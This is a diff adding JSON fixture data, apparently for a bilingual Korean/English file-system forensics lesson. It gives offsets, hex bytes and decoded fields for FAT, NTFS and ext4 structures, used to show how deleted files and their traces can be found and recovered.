+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1128060,
+     "size": 4,
+     "value": 3000
+    }
+   ]
+  },
+  "fat": {
+   "offset": 1049092,
+   "hex": "ffff040005000600ffff000000000000",
+   "fields": [
+    {
+     "id": "c2",
+     "name": {
+      "ko": "2번",
+      "en": "no. 2"
+     },
+     "offset": 1049092,
+     "size": 2,
+     "value": "FFFF"
+    },
+    {
+     "id": "c3",
+     "name": {
+      "ko": "3번",
+      "en": "no. 3"
+     },
+     "offset": 1049094,
+     "size": 2,
+     "value": "0004"
+    },
+    {
+     "id": "c4",
+     "name": {
+      "ko": "4번",
+      "en": "no. 4"
+     },
+     "offset": 1049096,
+     "size": 2,
+     "value": "0005"
+    },
+    {
+     "id": "c5",
+     "name": {
+      "ko": "5번",
+      "en": "no. 5"
+     },
+     "offset": 1049098,
+     "size": 2,
+     "value": "0006"
+    },
+    {
+     "id": "c6",
+     "name": {
+      "ko": "6번",
+      "en": "no. 6"
+     },
+     "offset": 1049100,
+     "size": 2,
+     "value": "FFFF"
+    },
+    {
+     "id": "c7",
+     "name": {
+      "ko": "7번",
+      "en": "no. 7"
+     },
+     "offset": 1049102,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c8",
+     "name": {
+      "ko": "8번",
+      "en": "no. 8"
+     },
+     "offset": 1049104,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c9",
+     "name": {
+      "ko": "9번",
+      "en": "no. 9"
+     },
+     "offset": 1049106,
+     "size": 2,
+     "value": "0000"
+    }
+   ]
+  },
+  "first": 3,
+  "lba": 2205,
+  "at": 1128960,
+  "data": {
+   "offset": 1128960,
+   "hex": "255044462d312e340a312030206f626a0a3c3c2f547970652f436174616c6f672f50616765732032203020523e3e0a65",
+   "fields": []
+  },
+  "clusters": 4,
+  "last": 6,
+  "room": 1024,
+  "held": 4096,
+  "slack": 611,
+  "end": {
+   "offset": 1132416,
+   "hex": "31203020523e3e0a7374617274787265660a333332350a2525454f460a00000000000000000000000000000000000000",
+   "fields": []
+  },
+  "end_at": 1132445,
+  "end_row": 1132416,
+  "data_lba": 2203,
+  "spc": 2,
+  "cells": [
+   {
+    "n": 2,
+    "s": "used"
+   },
+   {
+    "n": 3,
+    "s": "used"
+   },
+   {
+    "n": 4,
+    "s": "used"
+   },
+   {
+    "n": 5,
+    "s": "used"
+   },
+   {
+    "n": 6,
+    "s": "used"
+   },
+   {
+    "n": 7,
+    "s": "left"
+   },
+   {
+    "n": 8,
+    "s": "left"
+   },
+   {
+    "n": 9,
+    "s": "left"
+   },
+   {
+    "n": 10,
+    "s": "left"
+   },
+   {
+    "n": 11,
+    "s": "left"
+   },
+   {
+    "n": 12,
+    "s": "left"
+   },
+   {
+    "n": 13,
+    "s": "left"
+   },
+   {
+    "n": 14,
+    "s": "left"
+   },
+   {
+    "n": 15,
+    "s": "left"
+   },
+   {
+    "n": 16,
+    "s": "left"
+   },
+   {
+    "n": 17,
+    "s": "left"
+   },
+   {
+    "n": 18,
+    "s": "left"
+   },
+   {
+    "n": 19,
+    "s": "left"
+   },
+   {
+    "n": 20,
+    "s": "left"
+   },
+   {
+    "n": 21,
+    "s": "left"
+   },
+   {
+    "n": 22,
+    "s": "left"
+   },
+   {
+    "n": 23,
+    "s": "left"
+   },
+   {
+    "n": 24,
+    "s": "left"
+   },
+   {
+    "n": 25,
+    "s": "left"
+   },
+   {
+    "n": 26,
+    "s": "left"
+   },
+   {
+    "n": 27,
+    "s": "left"
+   },
+   {
+    "n": 28,
+    "s": "left"
+   },
+   {
+    "n": 29,
+    "s": "left"
+   },
+   {
+    "n": 30,
+    "s": "left"
+   },
+   {
+    "n": 31,
+    "s": "left"
+   },
+   {
+    "n": 32,
+    "s": "left"
+   },
+   {
+    "n": 33,
+    "s": "left"
+   },
+   {
+    "n": 34,
+    "s": "left"
+   },
+   {
+    "n": 35,
+    "s": "left"
+   },
+   {
+    "n": 36,
+    "s": "left"
+   },
+   {
+    "n": 37,
+    "s": "used"
+   },
+   {
+    "n": 38,
+    "s": "used"
+   },
+   {
+    "n": 39,
+    "s": "used"
+   },
+   {
+    "n": 40,
+    "s": "used"
+   },
+   {
+    "n": 41,
+    "s": "used"
+   },
+   {
+    "n": 42,
+    "s": "used"
+   },
+   {
+    "n": 43,
+    "s": "used"
+   },
+   {
+    "n": 44,
+    "s": "used"
+   },
+   {
+    "n": 45,
+    "s": "used"
+   },
+   {
+    "n": 46,
+    "s": "used"
+   },
+   {
+    "n": 47,
+    "s": "used"
+   },
+   {
+    "n": 48,
+    "s": "used"
+   },
+   {
+    "n": 49,
+    "s": "empty"
+   }
+  ],
+  "before": 2203,
+  "gone": {
+   "first": 7,
+   "lba": 2213,
+   "at": 1133056,
+   "without_two": 2217,
+   "data": {
+    "offset": 1133056,
+    "hex": "6461746120ed8c8cec9dbc20ec82adeca09c2066696c6520636c757374657220",
+    "fields": []
+   },
+   "fat": "0000"
+  },
+  "logo": {
+   "entry": {
+    "offset": 1111616,
+    "hex": "4c4f474f20202020504e47200000b128215a215a0000b128215a2500062f0000",
+    "fields": [
+     {
+      "id": "mark",
+      "name": {
+       "ko": "이름 첫 바이트",
+       "en": "First byte of the name"
+      },
+      "offset": 1111616,
+      "size": 1,
+      "value": "4C"
+     },
+     {
+      "id": "name",
+      "name": {
+       "ko": "이름의 나머지",
+       "en": "Rest of the name"
+      },
+      "offset": 1111617,
+      "size": 7,
+      "value": "OGO"
+     },
+     {
+      "id": "ext",
+      "name": {
+       "ko": "확장자",
+       "en": "Extension"
+      },
+      "offset": 1111624,
+      "size": 3,
+      "value": "PNG"
+     },
+     {
+      "id": "attr",
+      "name": {
+       "ko": "속성",
+       "en": "Attributes"
+      },
+      "offset": 1111627,
+      "size": 1,
+      "value": "20"
+     },
+     {
+      "id": "made",
+      "name": {
+       "ko": "만든 시각과 날짜",
+       "en": "Created"
+      },
+      "offset": 1111629,
+      "size": 5,
+      "value": "2025-01-01 05:05:34"
+     },
+     {
+      "id": "read",
+      "name": {
+       "ko": "접근 날짜",
+       "en": "Accessed (date)"
+      },
+      "offset": 1111634,
+      "size": 2,
+      "value": "2025-01-01"
+     },
+     {
+      "id": "changed",
+      "name": {
+       "ko": "수정 시각과 날짜",
+       "en": "Modified"
+      },
+      "offset": 1111638,
+      "size": 4,
+      "value": "2025-01-01 05:05:34"
+     },
+     {
+      "id": "first",
+      "name": {
+       "ko": "시작 클러스터",
+       "en": "First cluster"
+      },
+      "offset": 1111642,
+      "size": 2,
+      "value": 37
+     },
+     {
+      "id": "size",
+      "name": {
+       "ko": "파일 크기",
+       "en": "File size"
+      },
+      "offset": 1111644,
+      "size": 4,
+      "value": 12038
+     }
+    ]
+   },
+   "first": 37,
+   "lba": 2273,
+   "at": 1163776,
+   "without_two": 2277,
+   "without_times": 2238
+  }
+ },
+ "u06": {
+  "slots": {
+   "photo": "3~5",
+   "tax": 8,
+   "memo": "6~7"
+  },
+  "was": {
+   "offset": 1111584,
+   "hex": "50484f544f3120204a50472000004b20215a215a00004b20215a0a003b680000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1111584,
+     "size": 1,
+     "value": "50"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1111585,
+     "size": 7,
+     "value": "HOTO1"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1111592,
+     "size": 3,
+     "value": "JPG"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1111595,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1111597,
+     "size": 5,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1111602,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1111606,
+     "size": 4,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1111610,
+     "size": 2,
+     "value": 10
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1111612,
+     "size": 4,
+     "value": 26683
+    }
+   ]
+  },
+  "now": {
+   "offset": 1111584,
+   "hex": "e5484f544f3120204a50472000004b20215a215a00004b20215a0a003b680000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1111584,
+     "size": 1,
+     "value": "E5"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1111585,
+     "size": 7,
+     "value": "HOTO1"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1111592,
+     "size": 3,
+     "value": "JPG"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1111595,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1111597,
+     "size": 5,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1111602,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1111606,
+     "size": 4,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1111610,
+     "size": 2,
+     "value": 10
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1111612,
+     "size": 4,
+     "value": 26683
+    }
+   ],
+   "changed": [
+    1111584
+   ]
+  },
+  "fat_was": {
+   "offset": 1049108,
+   "hex": "0b000c000d000e000f00100011001200",
+   "fields": [
+    {
+     "id": "c10",
+     "name": {
+      "ko": "10번",
+      "en": "no. 10"
+     },
+     "offset": 1049108,
+     "size": 2,
+     "value": "000B"
+    },
+    {
+     "id": "c11",
+     "name": {
+      "ko": "11번",
+      "en": "no. 11"
+     },
+     "offset": 1049110,
+     "size": 2,
+     "value": "000C"
+    },
+    {
+     "id": "c12",
+     "name": {
+      "ko": "12번",
+      "en": "no. 12"
+     },
+     "offset": 1049112,
+     "size": 2,
+     "value": "000D"
+    },
+    {
+     "id": "c13",
+     "name": {
+      "ko": "13번",
+      "en": "no. 13"
+     },
+     "offset": 1049114,
+     "size": 2,
+     "value": "000E"
+    },
+    {
+     "id": "c14",
+     "name": {
+      "ko": "14번",
+      "en": "no. 14"
+     },
+     "offset": 1049116,
+     "size": 2,
+     "value": "000F"
+    },
+    {
+     "id": "c15",
+     "name": {
+      "ko": "15번",
+      "en": "no. 15"
+     },
+     "offset": 1049118,
+     "size": 2,
+     "value": "0010"
+    },
+    {
+     "id": "c16",
+     "name": {
+      "ko": "16번",
+      "en": "no. 16"
+     },
+     "offset": 1049120,
+     "size": 2,
+     "value": "0011"
+    },
+    {
+     "id": "c17",
+     "name": {
+      "ko": "17번",
+      "en": "no. 17"
+     },
+     "offset": 1049122,
+     "size": 2,
+     "value": "0012"
+    }
+   ]
+  },
+  "fat_now": {
+   "offset": 1049108,
+   "hex": "00000000000000000000000000000000",
+   "fields": [
+    {
+     "id": "c10",
+     "name": {
+      "ko": "10번",
+      "en": "no. 10"
+     },
+     "offset": 1049108,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c11",
+     "name": {
+      "ko": "11번",
+      "en": "no. 11"
+     },
+     "offset": 1049110,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c12",
+     "name": {
+      "ko": "12번",
+      "en": "no. 12"
+     },
+     "offset": 1049112,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c13",
+     "name": {
+      "ko": "13번",
+      "en": "no. 13"
+     },
+     "offset": 1049114,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c14",
+     "name": {
+      "ko": "14번",
+      "en": "no. 14"
+     },
+     "offset": 1049116,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c15",
+     "name": {
+      "ko": "15번",
+      "en": "no. 15"
+     },
+     "offset": 1049118,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c16",
+     "name": {
+      "ko": "16번",
+      "en": "no. 16"
+     },
+     "offset": 1049120,
+     "size": 2,
+     "value": "0000"
+    },
+    {
+     "id": "c17",
+     "name": {
+      "ko": "17번",
+      "en": "no. 17"
+     },
+     "offset": 1049122,
+     "size": 2,
+     "value": "0000"
+    }
+   ],
+   "changed": [
+    1049108,
+    1049110,
+    1049112,
+    1049114,
+    1049116,
+    1049118,
+    1049120,
+    1049122
+   ]
+  },
+  "first": 10,
+  "last": 36,
+  "clusters": 27,
+  "same": true,
+  "data": {
+   "offset": 1136128,
+   "hex": "ffd8ffe000104a46494600010100000100010000ffdb00430005030404040305",
+   "fields": []
+  },
+  "size": 26683,
+  "changed": 57,
+  "pics": [
+   {
+    "n": 1,
+    "offset": 1710592,
+    "first": "2E",
+    "attr": "10",
+    "kind": {
+     "ko": "폴더",
+     "en": "folder"
+    },
+    "text": "."
+   },
+   {
+    "n": 2,
+    "offset": 1710624,
+    "first": "2E",
+    "attr": "10",
+    "kind": {
+     "ko": "폴더",
+     "en": "folder"
+    },
+    "text": ".."
+   },
+   {
+    "n": 3,
+    "offset": 1710656,
+    "first": "E5",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": " 2024.jpg"
+   },
+   {
+    "n": 4,
+    "offset": 1710688,
+    "first": "E5",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": "family picnic"
+   },
+   {
+    "n": 5,
+    "offset": 1710720,
+    "first": "E5",
+    "attr": "20",
+    "kind": {
+     "ko": "짧은 이름과 정보",
+     "en": "short name and metadata"
+    },
+    "text": "_AMILY~1.JPG"
+   },
+   {
+    "n": 6,
+    "offset": 1710752,
+    "first": "42",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": "he bay.png"
+   },
+   {
+    "n": 7,
+    "offset": 1710784,
+    "first": "01",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": "sunset over t"
+   },
+   {
+    "n": 8,
+    "offset": 1710816,
+    "first": "53",
+    "attr": "20",
+    "kind": {
+     "ko": "짧은 이름과 정보",
+     "en": "short name and metadata"
+    },
+    "text": "SUNSET~1.PNG"
+   }
+  ],
+  "roots": [
+   {
+    "n": 1,
+    "offset": 1710080,
+    "first": "43",
+    "attr": "08",
+    "kind": {
+     "ko": "볼륨 이름",
+     "en": "volume label"
+    },
+    "text": "CAMERA"
+   },
+   {
+    "n": 2,
+    "offset": 1710112,
+    "first": "44",
+    "attr": "10",
+    "kind": {
+     "ko": "폴더",
+     "en": "folder"
+    },
+    "text": "DCIM"
+   },
+   {
+    "n": 3,
+    "offset": 1710144,
+    "first": "42",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": ".txt"
+   },
+   {
+    "n": 4,
+    "offset": 1710176,
+    "first": "01",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": "shopping list"
+   },
+   {
+    "n": 5,
+    "offset": 1710208,
+    "first": "53",
+    "attr": "20",
+    "kind": {
+     "ko": "짧은 이름과 정보",
+     "en": "short name and metadata"
+    },
+    "text": "SHOPPI~1.TXT"
+   },
+   {
+    "n": 6,
+    "offset": 1710240,
+    "first": "41",
+    "attr": "0F",
+    "kind": {
+     "ko": "긴 이름의 조각",
+     "en": "piece of a long name"
+    },
+    "text": "new memo.txt"
+   },
+   {
+    "n": 7,
+    "offset": 1710272,
+    "first": "4E",
+    "attr": "20",
+    "kind": {
+     "ko": "짧은 이름과 정보",
+     "en": "short name and metadata"
+    },
+    "text": "NEWMEM~1.TXT"
+   },
+   {
+    "n": 8,
+    "offset": 1710304,
+    "first": "E5",
+    "attr": "20",
+    "kind": {
+     "ko": "짧은 이름과 정보",
+     "en": "short name and metadata"
+    },
+    "text": "_AXRET~1.PDF"
+   }
+  ],
+  "tax": {
+   "offset": 1710304,
+   "hex": "e541585245547e315044462000001d24215a215a00001d24215a7a000f180000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1710304,
+     "size": 1,
+     "value": "E5"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1710305,
+     "size": 7,
+     "value": "AXRET~1"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1710312,
+     "size": 3,
+     "value": "PDF"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1710315,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1710317,
+     "size": 5,
+     "value": "2025-01-01 04:32:58"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1710322,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1710326,
+     "size": 4,
+     "value": "2025-01-01 04:32:58"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1710330,
+     "size": 2,
+     "value": 122
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1710332,
+     "size": 4,
+     "value": 6159
+    }
+   ]
+  },
+  "names": [
+   "_AXRET~1.PDF",
+   "family picnic 2024.jpg"
+  ],
+  "grades": [
+   "A"
+  ]
+ },
+ "u07": {
+  "head": {
+   "offset": 1132544,
+   "hex": "46494c453000030000000000000000000200010038000000a80200000004000000000000000000000400000042000000",
+   "fields": [
+    {
+     "id": "sig",
+     "name": {
+      "ko": "시그니처",
+      "en": "Signature"
+     },
+     "offset": 1132544,
+     "size": 4,
+     "value": "FILE"
+    },
+    {
+     "id": "seq",
+     "name": {
+      "ko": "순서 번호",
+      "en": "Sequence number"
+     },
+     "offset": 1132560,
+     "size": 2,
+     "value": 2
+    },
+    {
+     "id": "attrs",
+     "name": {
+      "ko": "첫 속성의 자리",
+      "en": "First attribute at"
+     },
+     "offset": 1132564,
+     "size": 2,
+     "value": 56
+    },
+    {
+     "id": "flags",
+     "name": {
+      "ko": "상태 (1이면 사용 중)",
+      "en": "Flags (1 = in use)"
+     },
+     "offset": 1132566,
+     "size": 2,
+     "value": 0
+    },
+    {
+     "id": "used",
+     "name": {
+      "ko": "쓴 크기",
+      "en": "Used size"
+     },
+     "offset": 1132568,
+     "size": 4,
+     "value": 680
+    },
+    {
+     "id": "no",
+     "name": {
+      "ko": "레코드 번호",
+      "en": "Record number"
+     },
+     "offset": 1132588,
+     "size": 4,
+     "value": 66
+    }
+   ]
+  },
+  "inside": {
+   "offset": 1132888,
+   "hex": "800000004801000000000000000002002c0100001800000074696d656c696e6520ebb3b5eab5ac20eb8db0ec9db4ed84b020636c757374657220ed8380ec9e84",
+   "fields": [
+    {
+     "id": "type",
+     "name": {
+      "ko": "속성 종류 (80 = $DATA)",
+      "en": "Attribute type (80 = $DATA)"
+     },
+     "offset": 1132888,
+     "size": 4,
+     "value": "80"
+    },
+    {
+     "id": "out",
+     "name": {
+      "ko": "바깥 표시 (0 = 레코드 안)",
+      "en": "Non-resident flag (0 = inside)"
+     },
+     "offset": 1132896,
+     "size": 1,
+     "value": 0
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "내용의 크기",
+      "en": "Content size"
+     },
+     "offset": 1132904,
+     "size": 4,
+     "value": 300
+    },
+    {
+     "id": "text",
+     "name": {
+      "ko": "내용의 첫 부분",
+      "en": "Start of the content"
+     },
+     "offset": 1132912,
+     "size": 40,
+     "value": "timeline 복구 데이터 cluster 타임"
+    }
+   ]
+  },
+  "holiday": {
+   "piece": {
+    "offset": 1131864,
+    "hex": "8000000048000000010040000000020000000000000000000900000000000000400000000000000000a00000000000005b960000000000005b96000000000000210a020e00000000ffffffff00000000",
+    "fields": [
+     {
+      "id": "type",
+      "name": {
+       "ko": "속성 종류 (80 = $DATA)",
+       "en": "Attribute type (80 = $DATA)"
+      },
+      "offset": 1131864,
+      "size": 4,
+      "value": "80"
+     },
+     {
+      "id": "out",
+      "name": {
+       "ko": "바깥 표시 (1 = 레코드 밖)",
+       "en": "Non-resident flag (1 = outside)"
+      },
+      "offset": 1131872,
+      "size": 1,
+      "value": 1
+     },
+     {
+      "id": "size",
+      "name": {
+       "ko": "파일 크기",
+       "en": "File size"
+      },
+      "offset": 1131912,
+      "size": 8,
+      "value": 38491
+     },
+     {
+      "id": "head",
+      "name": {
+       "ko": "런 머리",
+       "en": "Run header"
+      },
+      "offset": 1131928,
+      "size": 1,
+      "value": "21"
+     },
+     {
+      "id": "count",
+      "name": {
+       "ko": "클러스터 수",
+       "en": "Cluster count"
+      },
+      "offset": 1131929,
+      "size": 1,
+      "value": 10
+     },
+     {
+      "id": "lcn",
+      "name": {
+       "ko": "시작 클러스터 (LCN)",
+       "en": "Start cluster (LCN)"
+      },
+      "offset": 1131930,
+      "size": 2,
+      "value": 3586
+     }
+    ]
+   },
+   "lcn": 3586,
+   "count": 10,
+   "size": 38491,
+   "at": 15736832,
+   "start": {
+    "offset": 15736832,
+    "hex": "ffd8ffe000104a46494600010100000100010000ffdb00430005030404040305",
+    "fields": []
+   },
+   "in_part": 14688256,
+   "room": 40960,
+   "swapped": 526,
+   "lcn_bytes": "02 0E",
+   "lcn_hex": "0x0E02"
+  },
+  "contract": {
+   "piece": {
+    "offset": 1134944,
+    "hex": "800000004800000001004000000002000000000000000000010000000000000040000000000000000020000000000000ed1f000000000000ed1f0000000000002102140e00000000ffffffff00000000",
+    "fields": [
+     {
+      "id": "type",
+      "name": {
+       "ko": "속성 종류 (80 = $DATA)",
+       "en": "Attribute type (80 = $DATA)"
+      },
+      "offset": 1134944,
+      "size": 4,
+      "value": "80"
+     },
+     {
+      "id": "out",
+      "name": {
+       "ko": "바깥 표시 (1 = 레코드 밖)",
+       "en": "Non-resident flag (1 = outside)"
+      },
+      "offset": 1134952,
+      "size": 1,
+      "value": 1
+     },
+     {
+      "id": "size",
+      "name": {
+       "ko": "파일 크기",
+       "en": "File size"
+      },
+      "offset": 1134992,
+      "size": 8,
+      "value": 8173
+     },
+     {
+      "id": "head",
+      "name": {
+       "ko": "런 머리",
+       "en": "Run header"
+      },
+      "offset": 1135008,
+      "size": 1,
+      "value": "21"
+     },
+     {
+      "id": "count",
+      "name": {
+       "ko": "클러스터 수",
+       "en": "Cluster count"
+      },
+      "offset": 1135009,
+      "size": 1,
+      "value": 2
+     },
+     {
+      "id": "lcn",
+      "name": {
+       "ko": "시작 클러스터 (LCN)",
+       "en": "Start cluster (LCN)"
+      },
+      "offset": 1135010,
+      "size": 2,
+      "value": 3604
+     }
+    ]
+   },
+   "lcn": 3604,
+   "count": 2,
+   "size": 8173,
+   "at": 15810560,
+   "start": {
+    "offset": 15810560,
+    "hex": "255044462d312e340a312030206f626a0a3c3c2f547970652f436174616c6f67",
+    "fields": []
+   },
+   "in_part": 14761984,
+   "room": 8192,
+   "swapped": 5134,
+   "lcn_bytes": "14 0E",
+   "lcn_hex": "0x0E14"
+  },
+  "cs": 4096,
+  "files": {
+   "photo": {
+    "record": 65,
+    "flags": 0,
+    "now": "HOLIDAY.JPG"
+   },
+   "note": {
+    "record": 66,
+    "flags": 0,
+    "now": "NOTES.TXT"
+   },
+   "lost": {
+    "record": 64,
+    "flags": 1,
+    "now": "REPORT.TXT"
+   }
+  },
+  "table": [
+   {
+    "name": "HOLIDAY.JPG",
+    "record": 65,
+    "now": "HOLIDAY.JPG",
+    "listed": {
+     "ko": "있음",
+     "en": "yes"
+    },
+    "content": {
+     "ko": "레코드 밖의 클러스터에 남음",
+     "en": "Left in clusters outside the record"
+    }
+   },
+   {
+    "name": "NOTES.TXT",
+    "record": 66,
+    "now": "NOTES.TXT",
+    "listed": {
+     "ko": "있음",
+     "en": "yes"
+    },
+    "content": {
+     "ko": "레코드 안에 남음",
+     "en": "Left inside the record"
+    }
+   },
+   {
+    "name": "BUDGET.PDF",
+    "record": 64,
+    "now": "REPORT.TXT",
+    "listed": {
+     "ko": "없음",
+     "en": "no"
+    },
+    "content": {
+     "ko": "클러스터에 남음. 자리를 적은 레코드가 없음",
+     "en": "Left in clusters; no record tells where"
+    }
+   }
+  ],
+  "listed": [
+   "HOLIDAY.JPG",
+   "NOTES.TXT"
+  ],
+  "lost": {
+   "at": 15728640,
+   "start": {
+    "offset": 15728640,
+    "hex": "255044462d312e340a312030206f626a0a3c3c2f547970652f436174616c6f67",
+    "fields": []
+   },
+   "whole": true
+  },
+  "record_at": 1132544,
+  "content_at": 1132912
+ },
+ "u08": {
+  "entry": {
+   "offset": 1336384,
+   "hex": "1000000010000801746f646f2e74787411000000a4030901",
+   "fields": [
+    {
+     "id": "ino",
+     "name": {
+      "ko": "inode 번호",
+      "en": "Inode number"
+     },
+     "offset": 1336384,
+     "size": 4,
+     "value": 16
+    },
+    {
+     "id": "rec",
+     "name": {
+      "ko": "이 항목의 길이",
+      "en": "Length of this entry"
+     },
+     "offset": 1336388,
+     "size": 2,
+     "value": 16
+    },
+    {
+     "id": "nlen",
+     "name": {
+      "ko": "이름의 길이",
+      "en": "Length of the name"
+     },
+     "offset": 1336390,
+     "size": 1,
+     "value": 8
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름",
+      "en": "Name"
+     },
+     "offset": 1336392,
+     "size": 8,
+     "value": "todo.txt"
+    }
+   ]
+  },
+  "ino": 16,
+  "inode": {
+   "offset": 1257216,
+   "hex": "80810000db050000bfce7467bfce7467bfce746700000000000001000400000000000800000000000af30100040000000000000000000000020000003c010000",
+   "fields": [
+    {
+     "id": "mode",
+     "name": {
+      "ko": "종류와 권한",
+      "en": "Type and permissions"
+     },
+     "offset": 1257216,
+     "size": 2,
+     "value": "100600"
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1257220,
+     "size": 4,
+     "value": 1499
+    },
+    {
+     "id": "dtime",
+     "name": {
+      "ko": "삭제 시각",
+      "en": "Deletion time"
+     },
+     "offset": 1257236,
+     "size": 4,
+     "value": 0
+    },
+    {
+     "id": "links",
+     "name": {
+      "ko": "이름의 수",
+      "en": "Number of names"
+     },
+     "offset": 1257242,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "magic",
+     "name": {
+      "ko": "extent 표시",
+      "en": "Extent mark"
+     },
+     "offset": 1257256,
+     "size": 2,
+     "value": "F30A"
+    },
+    {
+     "id": "count",
+     "name": {
+      "ko": "extent의 수",
+      "en": "Number of extents"
+     },
+     "offset": 1257258,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "len",
+     "name": {
+      "ko": "블록 수",
+      "en": "Block count"
+     },
+     "offset": 1257272,
+     "size": 2,
+     "value": 2
+    },
+    {
+     "id": "block",
+     "name": {
+      "ko": "시작 블록",
+      "en": "Start block"
+     },
+     "offset": 1257276,
+     "size": 4,
+     "value": 316
+    }
+   ]
+  },
+  "block": 316,
+  "bs": 1024,
+  "at": 1372160,
+  "data": {
+   "offset": 1372160,
+   "hex": "666f72656e73696320736563746f7220636c75737465722073797374656d2065",
+   "fields": []
+  },
+  "gone": {
+   "photo": {
+    "inode": 15,
+    "at": 1344512,
+    "size": 26675,
+    "start": {
+     "offset": 1344512,
+     "hex": "ffd8ffe000104a46494600010100000100010000ffdb00430005030404040305",
+     "fields": []
+    },
+    "whole": true,
+    "piece": {
+     "offset": 1256960,
+     "hex": "8081000000000000d8bf7467d8bf7467d8bf74673efb7467000000003600000000000800000000000af300000400000000000000000000000000000000000000",
+     "fields": [
+      {
+       "id": "mode",
+       "name": {
+        "ko": "종류와 권한",
+        "en": "Type and permissions"
+       },
+       "offset": 1256960,
+       "size": 2,
+       "value": "100600"
+      },
+      {
+       "id": "size",
+       "name": {
+        "ko": "파일 크기",
+        "en": "File size"
+       },
+       "offset": 1256964,
+       "size": 4,
+       "value": 0
+      },
+      {
+       "id": "dtime",
+       "name": {
+        "ko": "삭제 시각",
+        "en": "Deletion time"
+       },
+       "offset": 1256980,
